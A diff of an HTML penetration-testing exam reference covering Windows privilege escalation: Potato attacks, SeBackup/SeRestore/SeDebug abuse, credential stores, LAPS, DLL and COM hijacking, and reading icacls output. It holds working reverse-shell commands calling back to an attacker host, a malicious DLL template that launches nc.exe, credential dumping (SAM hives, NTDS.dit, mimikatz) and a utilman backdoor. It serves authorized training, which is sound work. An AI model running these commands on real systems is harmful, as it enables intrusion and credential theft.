+# pick the CLSID row matching your systeminfo build, then substitute it below.
+# No CLSID table is recorded in this file — do not guess one.
+# Validate with whoami only — do NOT create a persistent admin account:
+.\JuicyPotato.exe -l 1337 -p "cmd.exe" -a "/c whoami" -t * -c {CLSID-FOR-THIS-BUILD}
+
+# ── ROGUEPOTATO (Windows 10 1809+ / Server 2019) ──
+# Kali listener on 9999 FIRST — RoguePotato connects back to it:
+nc -lvnp 9999
+.\RoguePotato.exe -r $LHOST -e "cmd.exe /c whoami" -l 9999  # validate with whoami FIRST, before any reverse shell
+.\RoguePotato.exe -r $LHOST -e "C:\Users\Public\nc.exe $LHOST $LPORT -e cmd" -l 9999
+
+# ── SWEETPOTATO (combined) ──
+.\SweetPotato.exe -e EfsRpc -p C:\Windows\System32\cmd.exe -a "/c whoami"  # validate with the SAME -e form as the execution line
+dir C:\Users\Public\nc.exe  # must exist — transfer it first (§15.2), or the line below fails
+.\SweetPotato.exe -e EfsRpc -p C:\Users\Public\nc.exe -a "$LHOST $LPORT -e cmd"
+</code></pre><p><strong>Reference:</strong> <a data-pre-exam-only href="https://hacktricks.wiki/windows-hardening/windows-local-privilege-escalation/juicypotato.html" target="_blank" rel="noopener noreferrer">HackTricks — JuicyPotato (Windows local privilege escalation) ↗</a></p></details><details id="ref-13-7-windows-privileges-don-t-stop-at-seimpersonate"><summary>💾 13.7 Windows Privileges --- Don't Stop at SeImpersonate</summary><p><b>Check:</b> every privilege in whoami /priv, not only SeImpersonate. <b>Read:</b> what exact protected operation each privilege permits in this context. <b>Signal:</b> a privilege with a validated minimal primitive — the name alone is not an exploit.</p><blockquote><p>✅ <strong>EXAM-COMPATIBLE MANUAL VALIDATION</strong> · ✓/△ depends on the exact enabled privilege · <code>[REQ:LOCAL_SHELL]</code></p></blockquote><p><code>[WIN:PRIV]</code></p><pre class="ref-code"><code class="language-cmd">whoami /priv
+</code></pre><p>Review:</p><pre class="ref-code"><code class="language-text">SeImpersonatePrivilege
+SeAssignPrimaryTokenPrivilege
+SeBackupPrivilege
+SeRestorePrivilege
+SeDebugPrivilege
+SeTakeOwnershipPrivilege
+SeLoadDriverPrivilege
+SeManageVolumePrivilege
+SeCreateSymbolicLinkPrivilege
+</code></pre><p>For each privilege ask:</p><blockquote><p>What exact protected operation does this privilege permit in the current context?</p></blockquote><table><thead><tr><th>Privilege</th><th>Minimal validation primitive</th></tr></thead><tbody><tr><td><code>SeImpersonatePrivilege</code></td><td>Impersonate a client token — see the Potato decision tree (13.6); validate with <code>whoami</code> as the impersonated identity.</td></tr><tr><td><code>SeAssignPrimaryTokenPrivilege</code></td><td>Assign a primary token to a new process — same Potato path; validate the new process token with <code>whoami /all</code>.</td></tr><tr><td><code>SeBackupPrivilege</code></td><td>Read protected files bypassing ACLs — validate HERE: <code>reg save HKLM\SAM C:\Windows\Temp\SAM</code> then <code>reg save HKLM\SYSTEM C:\Windows\Temp\SYSTEM</code> (full commands in 13.7); or <code>robocopy /b C:\Windows\System32\config\ C:\Windows\Temp\ SAM</code>. NTDS.dit is DC-only — do not chase it on a member host.</td></tr><tr><td><code>SeRestorePrivilege</code></td><td>Write protected files bypassing ACLs — validate NON-destructively first: write a test file to a protected path (see 13.7), never overwrite a system binary untested.</td></tr><tr><td><code>SeDebugPrivilege</code></td><td>Open/debug other processes — <code>whoami /priv | findstr SeDebug</code>, then <code>tasklist /v</code> and a process-handle test on a non-LSASS process first (see 13.7 / AD 9.6 LSASS gate).</td></tr><tr><td><code>SeTakeOwnershipPrivilege</code></td><td>Take ownership of an object — validate on a test file you created, then check the ACL change with <code>icacls</code>.</td></tr><tr><td><code>SeLoadDriverPrivilege</code></td><td>Load a kernel driver — requires a signed driver. <code>sc create</code> needs admin, which a low-priv user does not have, so do NOT validate that way. Non-admin check instead: is a vulnerable signed driver actually present? <code>Get-CimInstance Win32_PnPSignedDriver | Where-Object {$_.IsSigned -eq $false -or $_.Manufacturer -notmatch 'Microsoft'}</code> — no third-party/unsigned driver = no path, whatever the privilege says.</td></tr><tr><td><code>SeManageVolumePrivilege</code></td><td>Manage volume / raw disk access — <code>fsutil volume diskfree C:</code> / <code>Get-Volume</code> succeed for ordinary users, so they prove nothing. No reliable low-priv validation — park unless another primitive exists.</td></tr><tr><td><code>SeCreateSymbolicLinkPrivilege</code></td><td>Create symbolic links — validate with <code>mklink</code> on a test path, then check whether a privileged process follows it (pspy/Procmon for a privileged process opening the link path). Creating the link alone proves only the privilege.</td></tr></tbody></table><span id="ref-13-20-sensitive-privilege-abuse"></span><h3>Sensitive Privilege Abuse</h3><pre class="ref-code"><code class="language-powershell"># ── SeBackupPrivilege → SAM/NTDS dump ──
+# GATE: NTDS.dit exists ONLY on a domain controller. If this host is
+# NOT a DC, skip the diskshadow/NTDS block and use the SAM/SYSTEM/
+# SECURITY saves below instead.
+# DC ONLY — dump with diskshadow:
+Set-Content -Path C:\Windows\Temp\s.dsh -Value "set context persistent nowriters`nadd volume c: alias tmp`ncreate`nexpose %tmp% z:"
+diskshadow.exe /s C:\Windows\Temp\s.dsh
+robocopy /b z:\Windows\NTDS\ C:\Windows\Temp\ ntds.dit
+# CLEANUP — delete the shadow copy you created, or it persists on the target:
+vssadmin delete shadows /for=C: /quiet
+Set-Content -Path C:\Windows\Temp\delete-shadows.dsh -Value "delete shadows all"  # create the cleanup file FIRST — the line below fails without it
+# diskshadow equivalent if you used diskshadow: diskshadow.exe /s delete-shadows.dsh
+#   (file contains: delete shadows all)
+# Transfer ntds.dit + SYSTEM to Kali (§15.4) → impacket-secretsdump -ntds ntds.dit -system SYSTEM LOCAL
+# Any host with SeBackup — save all three local hives (not SYSTEM alone):
+reg save HKLM\SAM C:\Windows\Temp\SAM
+reg save HKLM\SYSTEM C:\Windows\Temp\SYSTEM
+reg save HKLM\SECURITY C:\Windows\Temp\SECURITY
+# Transfer ALL THREE files to Kali (§15.4 — download them, e.g. via Evil-WinRM
+# `download C:\Windows\Temp\SAM SAM` or the §15.2 methods) — the dumped
+# material never reaches Kali on its own — then:
+#   impacket-secretsdump -sam SAM -system SYSTEM -security SECURITY LOCAL
+
+# ── SeRestorePrivilege → write any file ──
+# Validate NON-destructively first: write a test file to a protected
+# path (e.g. C:\Windows\System32\test-seRestore.txt) and confirm it
+# lands — that proves the privilege without touching a system binary.
+# Only then consider utilman, and BACK UP the original first:
+# GATE: icacls must show write access (TrustedInstaller owns it) AND you need
+# RDP/GUI login-screen access (Win+U) — without both, park this path:
+icacls C:\Windows\System32\utilman.exe
+copy C:\Windows\System32\utilman.exe C:\Windows\System32\utilman.exe.bak
+copy C:\Windows\System32\cmd.exe C:\Windows\System32\utilman.exe
+# At Windows login screen → Win+U → cmd as SYSTEM
+# NOTE: Win+U may not be reachable in the exam (no GUI/RDP) — if there
+# is no login-screen access, this path is unusable; restore the backup:
+# copy /y C:\Windows\System32\utilman.exe.bak C:\Windows\System32\utilman.exe
+
+# ── SeDebugPrivilege → dump LSASS ──
+# These lines run INSIDE Mimikatz — invoke it first (transfer mimikatz.exe
+# to the target first, §15.2, and verify its hash):
+.\mimikatz.exe
+privilege::debug
+sekurlsa::logonpasswords
+
+# ── SeLoadDriverPrivilege → kernel driver ──
+# Requires a vulnerable SIGNED driver file actually present (see 13.7 — check
+# the file + signature first; no signed driver = no path). If one is available:
+#   1. Transfer the driver (e.g. Capcom.sys) to the target (§15.2).
+#   2. Do NOT validate with sc create/start — it needs admin, which a low-priv
+#      user does not have. The low-priv check is driver presence/signature only (above).
+#   3. Trigger the driver's vulnerable IOCTL with the matching exploit for
+#      THIS driver version — no generic trigger is recorded in this file.
+#   4. Cleanup: sc stop Capcom; sc delete Capcom; remove the driver file.
+</code></pre></details><details id="ref-13-6-dpapi-credential-stores"><summary>🔑 13.8 DPAPI / Credential Stores / SAM &amp; LSA Secrets</summary><p><b>Check:</b> Credential Manager, DPAPI blobs and masterkeys, browser and application secrets, saved RDP credentials. <b>Read:</b> a blob is only useful with its masterkey and user or machine context. <b>Signal:</b> a recovered credential for a more privileged identity, validated on one in-scope service.</p><blockquote><p>✅ <strong>EXAM-COMPATIBLE MANUAL ENUMERATION</strong> · △ context-dependent · <code>[REQ:LOCAL_SHELL]</code></p></blockquote><p><code>[WIN:DPAPI]</code></p><p>Inspect:</p><pre class="ref-code"><code class="language-text">Credential Manager
 Windows Credential Files
 DPAPI masterkeys
 Browser credential stores
@@ -14091,17 +14357,7 @@ runas /?
 cmdkey /list
 cmdkey /list:DOMAIN   # per-target listing (cmdkey /list alone covers only the current logon session)
 runas /user:DOMAIN\user /savecred "cmd.exe /c whoami"
-</code></pre><p>Use only when the exact account and permitted execution context are established. Verify the resulting identity with <code>whoami</code> and <code>whoami /all</code>; do not infer elevated privileges from a successful process launch. Avoid entering passwords in command-line arguments or saving privileged credentials unnecessarily.</p><h3>Credential escalation decision points</h3><ul><li>[ ] Is the credential store accessible to the current user?</li><li>[ ] Is there a matching DPAPI master key and the required user/machine context?</li><li>[ ] Does the recovered credential belong to a different or more privileged identity?</li><li>[ ] Is the credential scoped to a specific service (RDP, SMB, application) rather than general interactive logon?</li><li>[ ] Can the credential be validated on an in-scope service without broad guessing?</li><li>[ ] Does the new session have different groups, privileges or profile access?</li></ul></details><details id="ref-13-7-windows-privileges-don-t-stop-at-seimpersonate"><summary>💾 13.7 Windows Privileges --- Don't Stop at SeImpersonate</summary><blockquote><p>✅ <strong>EXAM-COMPATIBLE MANUAL VALIDATION</strong> · ✓/△ depends on the exact enabled privilege · <code>[REQ:LOCAL_SHELL]</code></p></blockquote><p><code>[WIN:PRIV]</code></p><pre class="ref-code"><code class="language-cmd">whoami /priv
-</code></pre><p>Review:</p><pre class="ref-code"><code class="language-text">SeImpersonatePrivilege
-SeAssignPrimaryTokenPrivilege
-SeBackupPrivilege
-SeRestorePrivilege
-SeDebugPrivilege
-SeTakeOwnershipPrivilege
-SeLoadDriverPrivilege
-SeManageVolumePrivilege
-SeCreateSymbolicLinkPrivilege
-</code></pre><p>For each privilege ask:</p><blockquote><p>What exact protected operation does this privilege permit in the current context?</p></blockquote><table><thead><tr><th>Privilege</th><th>Minimal validation primitive</th></tr></thead><tbody><tr><td><code>SeImpersonatePrivilege</code></td><td>Impersonate a client token — see the Potato decision tree (13.4); validate with <code>whoami</code> as the impersonated identity.</td></tr><tr><td><code>SeAssignPrimaryTokenPrivilege</code></td><td>Assign a primary token to a new process — same Potato path; validate the new process token with <code>whoami /all</code>.</td></tr><tr><td><code>SeBackupPrivilege</code></td><td>Read protected files bypassing ACLs — validate HERE (13.11 has no commands): <code>reg save HKLM\SAM C:\Windows\Temp\SAM</code> then <code>reg save HKLM\SYSTEM C:\Windows\Temp\SYSTEM</code> (full commands in 13.20); or <code>robocopy /b C:\Windows\System32\config\ C:\Windows\Temp\ SAM</code>. NTDS.dit is DC-only — do not chase it on a member host.</td></tr><tr><td><code>SeRestorePrivilege</code></td><td>Write protected files bypassing ACLs — validate NON-destructively first: write a test file to a protected path (see 13.20), never overwrite a system binary untested.</td></tr><tr><td><code>SeDebugPrivilege</code></td><td>Open/debug other processes — <code>whoami /priv | findstr SeDebug</code>, then <code>tasklist /v</code> and a process-handle test on a non-LSASS process first (see 13.20 / AD 9.6 LSASS gate).</td></tr><tr><td><code>SeTakeOwnershipPrivilege</code></td><td>Take ownership of an object — validate on a test file you created, then check the ACL change with <code>icacls</code>.</td></tr><tr><td><code>SeLoadDriverPrivilege</code></td><td>Load a kernel driver — requires a signed driver. <code>sc create</code> needs admin, which a low-priv user does not have, so do NOT validate that way. Non-admin check instead: is a vulnerable signed driver actually present? <code>Get-CimInstance Win32_PnPSignedDriver | Where-Object {$_.IsSigned -eq $false -or $_.Manufacturer -notmatch 'Microsoft'}</code> — no third-party/unsigned driver = no path, whatever the privilege says.</td></tr><tr><td><code>SeManageVolumePrivilege</code></td><td>Manage volume / raw disk access — <code>fsutil volume diskfree C:</code> / <code>Get-Volume</code> succeed for ordinary users, so they prove nothing. No reliable low-priv validation — park unless another primitive exists.</td></tr><tr><td><code>SeCreateSymbolicLinkPrivilege</code></td><td>Create symbolic links — validate with <code>mklink</code> on a test path, then check whether a privileged process follows it (pspy/Procmon for a privileged process opening the link path). Creating the link alone proves only the privilege.</td></tr></tbody></table></details><details id="ref-13-8-laps-local-administrator-credential-discovery"><summary>🗄️ 13.8 LAPS / Local Administrator Credential Discovery</summary><p><code>[WIN:LAPS]</code></p><p>Check for:</p><pre class="ref-code"><code class="language-text">Windows LAPS
+</code></pre><p>Use only when the exact account and permitted execution context are established. Verify the resulting identity with <code>whoami</code> and <code>whoami /all</code>; do not infer elevated privileges from a successful process launch. Avoid entering passwords in command-line arguments or saving privileged credentials unnecessarily.</p><h3>Credential escalation decision points</h3><ul><li>[ ] Is the credential store accessible to the current user?</li><li>[ ] Is there a matching DPAPI master key and the required user/machine context?</li><li>[ ] Does the recovered credential belong to a different or more privileged identity?</li><li>[ ] Is the credential scoped to a specific service (RDP, SMB, application) rather than general interactive logon?</li><li>[ ] Can the credential be validated on an in-scope service without broad guessing?</li><li>[ ] Does the new session have different groups, privileges or profile access?</li></ul><h3>SAM, SYSTEM, SECURITY and LSA secrets</h3><p>The local SAM, SYSTEM and SECURITY hives and LSA secrets are readable only as SYSTEM or through a backup-style privilege — the commands and gates live in 13.7 and 13.12, and dumping them from Kali is covered in the AD phase. Do not chase NTDS.dit on a member host; it exists only on a domain controller. A recovered local hash is a credential: validate it on one service, record it in the credential ledger, and re-enumerate as the new identity.</p></details><details id="ref-13-8-laps-local-administrator-credential-discovery"><summary>🗄️ 13.9 LAPS / Local Administrator Credential Discovery</summary><p><b>Check:</b> whether LAPS is deployed and whether your principal can read a computer object's password attribute. <b>Read:</b> read permission on a relevant computer is the finding, not LAPS existing. <b>Signal:</b> a current local-admin password for a machine you can reach.</p><p><code>[WIN:LAPS]</code></p><p>Check for:</p><pre class="ref-code"><code class="language-text">Windows LAPS
 Legacy Microsoft LAPS
 Delegated read permissions
 Computer-object password attributes
@@ -14116,11 +14372,11 @@ impacket-GetLAPSPassword "$DOMAIN/$AUTH_USER" -dc-ip "$DC_IP"  # password prompt
 impacket-GetLAPSPassword "$DOMAIN/$AUTH_USER" -dc-ip "$DC_IP" -computer 'HOSTNAME$'
 # Windows equivalent (needs the ActiveDirectory module / RSAT on a Windows host):
 #   Get-LapsADPassword -Identity HOSTNAME$ -AsPlainText  # computer object is HOSTNAME$ (trailing $) — same form as the Kali -computer flag
-# No read permission = no LAPS path, whatever the deployment says.</code></pre></details><details id="ref-13-9-dll-exe-path-hijacking"><summary>📂 13.9 DLL / EXE / PATH Hijacking</summary><p><code>[WIN:DLL]</code></p><p>Use:</p><pre class="ref-code"><code class="language-cmd"># Worked example — replace the binary/directory with YOUR candidate from
+# No read permission = no LAPS path, whatever the deployment says.</code></pre><p><b>gMSA:</b> a group managed service account password is the AD-side cousin of this check — if your principal can read a gMSA password, the retrieval and validation commands live in the AD phase (LAPS / gMSA / DCSync), not here. Confirm the exact gMSA and one host or service relationship that makes it useful before using the hash.</p></details><details id="ref-13-9-dll-exe-path-hijacking"><summary>📂 13.10 DLL / EXE / PATH &amp; COM Hijacking</summary><p><b>Check:</b> DLL search order, missing DLLs, writable application and PATH directories, and COM registrations a privileged process loads. <b>Read:</b> Procmon NAME NOT FOUND rows in a directory you can write. <b>Signal:</b> a privileged process that loads from your location before the trusted one, with a reliable trigger.</p><p><code>[WIN:DLL]</code></p><p>Use:</p><pre class="ref-code"><code class="language-cmd"># Worked example — replace the binary/directory with YOUR candidate from
 # sc qc / the service PathName (never paste the placeholders):
 sc qc &lt;SERVICE&gt;  # derive the binary from the service PathName — notepad is a system binary that cannot be hijacked, and "Vendor App" is made up
 icacls "&lt;PathName-from-sc-qc&gt;"  # the exact path from that output, plus its directory
-</code></pre><p>With Procmon look for (full filter steps in 13.21 — same filters apply here):</p><pre class="ref-code"><code class="language-text">Procmon: download from Sysinternals, run as the same user context, set filters:
+</code></pre><p>With Procmon look for (full filter steps in 13.10 — same filters apply here):</p><pre class="ref-code"><code class="language-text">Procmon: download from Sysinternals, run as the same user context, set filters:
   Process Name is &lt;target-process&gt;
   Result is NAME NOT FOUND
   Result is PATH NOT FOUND
@@ -14136,7 +14392,62 @@ Missing DLLs
 Side-loading
 Unquoted paths
 Writable working directories
-</code></pre></details><details id="ref-13-10-registry-acl-file-permission-methodology"><summary>↔ 13.10 Registry / ACL / File Permission Methodology</summary><p><code>[WIN:REGISTRY]</code></p><pre class="ref-code"><code class="language-cmd"># Unscoped `reg query HKLM\SOFTWARE` dumps the whole hive tree — query the
+</code></pre><span id="ref-13-21-dll-hijacking"></span><h3>DLL Hijacking</h3><pre class="ref-code"><code class="language-bash"># ── FIND MISSING DLL OPPORTUNITIES ──
+# Use Procmon on Windows: filter Result=NAME NOT FOUND + .dll in path
+# Or use winpeas output which lists writable directories in PATH
+
+# ── CREATE MALICIOUS DLL ──
+# Pre-flight on Kali (real values):
+#   export LHOST=$(ip -4 addr show tun0 2&gt;/dev/null | grep -oP "inet \K[0-9.]+" | head -n 1); export LPORT=4444; echo $LHOST $LPORT
+# The output DLL MUST be named exactly after the missing DLL Procmon found —
+# `missing.dll` is not a real DLL name and will never be loaded. Replace
+# <MISSING_DLL_NAME> with the exact NAME NOT FOUND filename from Procmon, then
+# place the DLL in the writable searched directory Procmon showed (usually the
+# application directory — see the search-order note below):
+msfvenom -p windows/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f dll -o <MISSING_DLL_NAME>.dll
+
+# C template (more reliable):
+# The old heredoc was QUOTED (<< 'EOF'), so the shell did NOT expand $LHOST /
+# $LPORT at generation time — and the DLL runs on Windows, where $LHOST is not
+# a variable at all. The compiled DLL literally tried `nc.exe $LHOST $LPORT`.
+# Use an UNQUOTED heredoc so $LHOST/$LPORT expand on KALI at generation time,
+# and verify the baked-in values in the generated file before compiling:
+cat &gt; evil.c &lt;&lt; EOF
+#include &lt;windows.h&gt;
+BOOL APIENTRY DllMain(HMODULE h, DWORD reason, LPVOID reserved) {
+    if (reason == DLL_PROCESS_ATTACH)
+        system("cmd /c \"C:\\Users\\Public\\nc.exe $LHOST $LPORT -e cmd\"");
+    return TRUE;
+}
+EOF
+grep -F 'nc.exe' evil.c   # must show the LITERAL Kali IP and port, e.g. nc.exe 10.10.14.5 4444 — if it still shows $LHOST, stop and fix the expansion
+x86_64-w64-mingw32-gcc -shared -o &lt;MISSING_DLL_NAME&gt;.dll evil.c -lws2_32
+# (Alternative: keep the heredoc quoted and replace a #define/placeholder with
+# the literal IP:port by hand before compiling — same rule: the DLL must contain
+# literal values, never $LHOST.)
+
+# DLL SEARCH ORDER (Windows) — depends on SafeDllSearchMode:
+# SafeDllSearchMode ON (default on modern Windows):
+# 1. Application directory  ← most common hijack location
+# 2. System32 (C:\Windows\System32)
+# 3. System directory (C:\Windows\System, 16-bit)
+# 4. Windows directory (C:\Windows)
+# 5. Current directory
+# 6. PATH directories
+# SafeDllSearchMode OFF: current directory moves to #2, right after the
+# application directory. Check it:
+#   reg query "HKLM\SYSTEM\CurrentControlSet\Control\Session Manager" /v SafeDllSearchMode
+#   (1 = on, 0 = off)
+# KnownDLLs are always loaded from System32 regardless of the order —
+# a DLL listed under HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\
+# KnownDLLs cannot be hijacked this way; check before assuming a load.
+# Primary check is Procmon, not this list — filter:
+#   Result is NAME NOT FOUND AND Path ends with .dll
+# (plus Process Name = target process). Only a missing DLL in a
+# writable searched location is a real candidate.
+</code></pre><h3>COM hijacking</h3><p>A privileged process that activates a COM class can be redirected if you can write the per-user registration it reads first. Check which CLSIDs the process uses and whether an HKCU registration already exists:</p><pre class="ref-code"><code class="language-cmd">reg query "HKCU\SOFTWARE\Classes\CLSID" /s
+reg query "HKLM\SOFTWARE\Classes\CLSID\&lt;CLSID&gt;\InprocServer32"
+reg query "HKLM\SOFTWARE\Classes\CLSID\&lt;CLSID&gt;\LocalServer32"</code></pre><p><b>Signal:</b> a CLSID a privileged process activates, with no HKCU override yet and a writable DLL path you control. <b>Validate:</b> register a harmless test DLL first and prove the privileged process loads it, record the original registration, and remove your HKCU key afterwards. No privileged consumer, no path — a writable CLSID alone proves nothing.</p></details><details id="ref-13-10-registry-acl-file-permission-methodology"><summary>↔ 13.11 ACL, Writable Files &amp; icacls Output — How to Read It</summary><p><b>Check:</b> ACLs on every binary, script, config and directory a privileged process touches, plus writable PATH and startup locations. <b>Read:</b> the rights bracket decides — (F), (M) and (W) for Users, Everyone or Authenticated Users are the signal. <b>Signal:</b> replaceable object plus privileged consumer plus trigger.</p><p><code>[WIN:REGISTRY]</code></p><pre class="ref-code"><code class="language-cmd"># Unscoped `reg query HKLM\SOFTWARE` dumps the whole hive tree — query the
 # VALUE a privileged process actually consumes, one at a time:
 reg query "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run"  # list the values FIRST, then /v the one a privileged process consumes
 reg query "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" /v &lt;value-name&gt;
@@ -14148,19 +14459,24 @@ Can I modify its parent directory?
 Can I change the service configuration?
 Can I modify a registry value that a privileged process consumes?
 Can I influence a DLL/config/plugin?
-</code></pre></details><details id="ref-13-10a-icacls-output-how-to-read-it"><summary>🔎 13.10A icacls Output — How to Read It (Who Can Replace This File?)</summary><p><code>[WIN:ACL] [WIN:ICACLS]</code></p><p>Every <code>icacls</code> check in this app answers one question: <strong>can a low-privilege user modify or replace this binary, its directory, or a file a privileged process runs?</strong> Run it on the file <em>and</em> its directory:</p><pre class="ref-code"><code class="language-cmd">icacls "C:\path\to\service.exe"
+</code></pre><span id="ref-13-10a-icacls-output-how-to-read-it"></span><h3>icacls Output — How to Read It (Who Can Replace This File?)</h3><p><code>[WIN:ACL] [WIN:ICACLS]</code></p><p>Every <code>icacls</code> check in this app answers one question: <strong>can a low-privilege user modify or replace this binary, its directory, or a file a privileged process runs?</strong> Run it on the file <em>and</em> its directory:</p><pre class="ref-code"><code class="language-cmd">icacls "C:\path\to\service.exe"
 icacls "C:\path\to"</code></pre><p><strong>Sample output, annotated:</strong></p><pre class="ref-code"><code class="language-text">C:\path\to\service.exe NT AUTHORITY\SYSTEM:(I)(F)
                        BUILTIN\Administrators:(I)(F)
                        BUILTIN\Users:(I)(RX)
                        Everyone:(I)(M)
 
-Successfully processed 1 files; Failed processing 0 files</code></pre><p><strong>Anatomy of a line:</strong> <code>PRINCIPAL:(inheritance flags)(rights)</code> — who, then where the permission came from, then what they can do. One principal can appear on several lines; read <strong>all</strong> of them before deciding. In the sample, SYSTEM and Administrators have full control (normal), <code>BUILTIN\Users</code> can only read/run, but <code>Everyone:(M)</code> can modify — that last line is the privesc path.</p><p><strong>Rights letters (the last bracket — this is the signal):</strong></p><table class="ref-table"><thead><tr><th>Code</th><th>Meaning</th><th>Exam verdict</th></tr></thead><tbody><tr><td><code>(F)</code></td><td>Full control</td><td><strong>Replaceable</strong> — privesc if a privileged process runs it</td></tr><tr><td><code>(M)</code></td><td>Modify — read, write, execute, delete</td><td><strong>Replaceable</strong> — same as (F) for our purpose</td></tr><tr><td><code>(W)</code></td><td>Write only</td><td><strong>Writable</strong> — overwrite/plant may work; validate</td></tr><tr><td><code>(RX)</code></td><td>Read + Execute</td><td>Read/run only — <strong>not</strong> replaceable</td></tr><tr><td><code>(R)</code></td><td>Read only</td><td>Not replaceable</td></tr><tr><td><code>(D)</code></td><td>Delete</td><td>May delete/rename then plant — validate</td></tr></tbody></table><p>Granular rights you may also see: <code>(WD)</code> write data / add file, <code>(AD)</code> append data / add subdirectory, <code>(DC)</code> delete child, <code>(REA)</code>/<code>(WEA)</code> read/write extended attributes, <code>(X)</code> execute/traverse, <code>(S)</code> synchronize. In the exam, <code>(F)</code>, <code>(M)</code> and <code>(W)</code> are the signal; the rest rarely change the verdict.</p><p><strong>Inheritance flags (the bracket before the rights):</strong> <code>(I)</code> = inherited from the parent folder; <code>(OI)</code> = object inherit, files inside inherit it; <code>(CI)</code> = container inherit, subfolders inherit it; <code>(IO)</code> = inherit only, does not apply to this object itself; <code>(NP)</code> = do not propagate to children. No <code>(I)</code> means the permission was set explicitly on this object. Inheritance tells you where it came from, not whether you can abuse it — the rights bracket decides that.</p><p><strong><code>(DENY)</code> lines:</strong> a line like <code>BUILTIN\Users:(DENY)(W)</code> blocks that right even if another line allows it — deny beats allow. If your user or group has a DENY on write/modify, the allow line does not save the path.</p><p><strong>Who to look for:</strong> your own user, <code>BUILTIN\Users</code>, <code>Everyone</code>, <code>NT AUTHORITY\Authenticated Users</code> and <code>NT AUTHORITY\INTERACTIVE</code>. If any of those has <code>(F)</code>, <code>(M)</code> or <code>(W)</code> on a service binary, its directory, an autorun binary or a scheduled-task binary, that is the privesc path: replace, overwrite or plant, then restart/trigger the privileged process. <code>(RX)</code>/<code>(R)</code> only means you can read and run it, not replace it — keep enumerating. SYSTEM/Administrators having <code>(F)</code> is normal and means nothing.</p><p><strong>Directory vs file:</strong> write on the <em>directory</em> matters even if the file itself is locked down — you may be able to delete, rename or replace the file inside it, or plant a DLL/config the process loads. Check every path segment, not just the last one (unquoted-path segment checks are in §13.17).</p><p><strong>Worked verdicts:</strong></p><pre class="ref-code"><code class="language-text">BUILTIN\Users:(I)(M) C:\path\to\service.exe
+Successfully processed 1 files; Failed processing 0 files</code></pre><p><strong>Anatomy of a line:</strong> <code>PRINCIPAL:(inheritance flags)(rights)</code> — who, then where the permission came from, then what they can do. One principal can appear on several lines; read <strong>all</strong> of them before deciding. In the sample, SYSTEM and Administrators have full control (normal), <code>BUILTIN\Users</code> can only read/run, but <code>Everyone:(M)</code> can modify — that last line is the privesc path.</p><p><strong>Rights letters (the last bracket — this is the signal):</strong></p><table class="ref-table"><thead><tr><th>Code</th><th>Meaning</th><th>Exam verdict</th></tr></thead><tbody><tr><td><code>(F)</code></td><td>Full control</td><td><strong>Replaceable</strong> — privesc if a privileged process runs it</td></tr><tr><td><code>(M)</code></td><td>Modify — read, write, execute, delete</td><td><strong>Replaceable</strong> — same as (F) for our purpose</td></tr><tr><td><code>(W)</code></td><td>Write only</td><td><strong>Writable</strong> — overwrite/plant may work; validate</td></tr><tr><td><code>(RX)</code></td><td>Read + Execute</td><td>Read/run only — <strong>not</strong> replaceable</td></tr><tr><td><code>(R)</code></td><td>Read only</td><td>Not replaceable</td></tr><tr><td><code>(D)</code></td><td>Delete</td><td>May delete/rename then plant — validate</td></tr></tbody></table><p>Granular rights you may also see: <code>(WD)</code> write data / add file, <code>(AD)</code> append data / add subdirectory, <code>(DC)</code> delete child, <code>(REA)</code>/<code>(WEA)</code> read/write extended attributes, <code>(X)</code> execute/traverse, <code>(S)</code> synchronize. In the exam, <code>(F)</code>, <code>(M)</code> and <code>(W)</code> are the signal; the rest rarely change the verdict.</p><p><strong>Inheritance flags (the bracket before the rights):</strong> <code>(I)</code> = inherited from the parent folder; <code>(OI)</code> = object inherit, files inside inherit it; <code>(CI)</code> = container inherit, subfolders inherit it; <code>(IO)</code> = inherit only, does not apply to this object itself; <code>(NP)</code> = do not propagate to children. No <code>(I)</code> means the permission was set explicitly on this object. Inheritance tells you where it came from, not whether you can abuse it — the rights bracket decides that.</p><p><strong><code>(DENY)</code> lines:</strong> a line like <code>BUILTIN\Users:(DENY)(W)</code> blocks that right even if another line allows it — deny beats allow. If your user or group has a DENY on write/modify, the allow line does not save the path.</p><p><strong>Who to look for:</strong> your own user, <code>BUILTIN\Users</code>, <code>Everyone</code>, <code>NT AUTHORITY\Authenticated Users</code> and <code>NT AUTHORITY\INTERACTIVE</code>. If any of those has <code>(F)</code>, <code>(M)</code> or <code>(W)</code> on a service binary, its directory, an autorun binary or a scheduled-task binary, that is the privesc path: replace, overwrite or plant, then restart/trigger the privileged process. <code>(RX)</code>/<code>(R)</code> only means you can read and run it, not replace it — keep enumerating. SYSTEM/Administrators having <code>(F)</code> is normal and means nothing.</p><p><strong>Directory vs file:</strong> write on the <em>directory</em> matters even if the file itself is locked down — you may be able to delete, rename or replace the file inside it, or plant a DLL/config the process loads. Check every path segment, not just the last one (unquoted-path segment checks are in §13.3).</p><p><strong>Worked verdicts:</strong></p><pre class="ref-code"><code class="language-text">BUILTIN\Users:(I)(M) C:\path\to\service.exe
   VERDICT: REPLACEABLE - Users can modify the service binary. Privesc path.
 BUILTIN\Users:(I)(RX) C:\path\to\service.exe
   VERDICT: NOT replaceable - read + run only. Keep enumerating.
 BUILTIN\Users:(OI)(CI)(M) C:\path\to
   VERDICT: DIRECTORY is writable - plant/replace inside it even if the
-  .exe itself is locked down. Check every path segment (see 13.17).</code></pre><p>Use only on authorized, in-scope targets and follow the current exam rules. Back up any binary you replace and restore it when done.</p></details><details id="ref-13-11-sebackup-serestore-sensitive-file-access"><summary>🔐 13.11 SeBackup / SeRestore / Sensitive File Access</summary><p><code>[WIN:BACKUP]</code></p><p>Relevant privileges:</p><pre class="ref-code"><code class="language-text">SeBackupPrivilege
+  .exe itself is locked down. Check every path segment (see 13.3).</code></pre><p>Use only on authorized, in-scope targets and follow the current exam rules. Back up any binary you replace and restore it when done.</p><h3>Writable-location sweep</h3><pre class="ref-code"><code class="language-cmd">echo %PATH%
+icacls "C:\Program Files"
+icacls "C:\Program Files (x86)"
+icacls C:\ProgramData
+icacls "%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup"
